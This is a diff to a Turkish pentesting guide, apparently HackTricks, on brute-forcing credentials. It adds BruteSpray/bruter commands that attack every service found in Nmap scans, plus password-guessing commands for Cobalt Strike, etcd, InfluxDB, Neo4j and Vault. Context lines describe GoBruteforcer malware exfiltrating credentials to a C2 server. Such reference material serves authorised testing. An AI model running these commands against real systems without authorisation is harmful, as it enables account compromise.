@@ -105,6 +105,19 @@ GoBruteforcer kötü amaçlı yazılımının tarama iş akışında aşağıdak
 - **Bulunan sonuçları dışarı aktarın** ; örneğin `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` gibi küçük HTTP GET sinyalleri gönderin (hizmet kodları: `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`) ve dikkat çekmemek için yaygın bir tarayıcı User-Agent'ını yeniden kullanın.
 - **phpMyAdmin parola denemesi** , `GET /index.php?lang=en` ile olası yaklaşık 80 yolu kaba kuvvetle deneyebilir, PMA belirteçlerini (`pmahomme` teması/`phpmyadmin.css`/`navigation.php`) algılayabilir ve kimlik doğrulama yöntemini belirlemek için `codemirror.css?v=X.Y.Z` sürümünü ayrıştırabilir: `<4.9` sürümleri GET parametreleri `pma_username`/`pma_password` değerlerini kabul eder; `>=4.9` sürümleri ise `server=1`, CSRF `token` ve aynı kimlik bilgileriyle POST kullanır.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Tarama Dosyalarından Kaba Kuvvet
+
+Bir hizmet için araç başlatmak yerine bağlantı noktası taramasında bulunan her hizmeti test etmek için [BruteSpray](https://github.com/x90skysn3k/brutespray) ve [bruter](https://github.com/vflame6/bruter), Nmap (GNMAP/XML), Nessus ve Nexpose çıktısını okur ve keşfedilen her hizmet için ilgili modülü seçer.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>Hizmetler
 
 Hizmet adına göre alfabetik olarak sıralanmıştır.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [kaba kuvvet aracı](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Cobalt Strike Ekip Sunucusu
+
+Operatörler ekip sunucusuna tek bir ortak parolayla bağlanır; bu nedenle tahmin edilecek kullanıcı adı yoktur: yalnızca parolalar denenir.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Kimlik doğrulaması gerektirmeyen erişim ve belirteç tabanlı 2.x API hakkında bilgi için [Pentesting InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md) sayfasına bakın.
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+Varsayılan olarak Neo4j, 3 başarısız oturum açma girişiminin ardından hesabı 5 saniyeliğine kilitler ve kilitli bir hesap doğru parola girilse bile reddedilir; bu nedenle hız sınırlaması olmadan parola tahmini yapmak geçerli parolayı gözden kaçırabilir.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Vault’ta kullanıcı hesabının kilitlenmesi, `userpass`, `ldap` ve `approle` kimlik doğrulama yöntemlerinde varsayılan olarak etkindir: 5 başarısız oturum açma girişimi kullanıcıyı 15 dakika boyunca kilitler ve kilitli kullanıcı kilit süresi dolana kadar oturum açamaz.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -1040,4 +1093,9 @@ Yaygın uygulama karmalarını kırma
 - [15] [hate_crack LLM hedef politikası](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [bkcrack kullanımı](https://github.com/kimci86/bkcrack/blob/master/readme.md)
 - [17] [bkcrack bilinen açık metin öğreticisi](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [BruteSpray deposu ve kullanımı](https://github.com/x90skysn3k/brutespray)
+- [19] [bruter deposu ve kullanımı](https://github.com/vflame6/bruter)
+- [20] [Cobalt Strike kullanıcı kılavuzu: Team Server'ı başlatma](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Neo4j yapılandırma ayarları: `dbms.security.auth_max_failed_attempts` ve `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Vault kullanıcı kilitlemesi](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
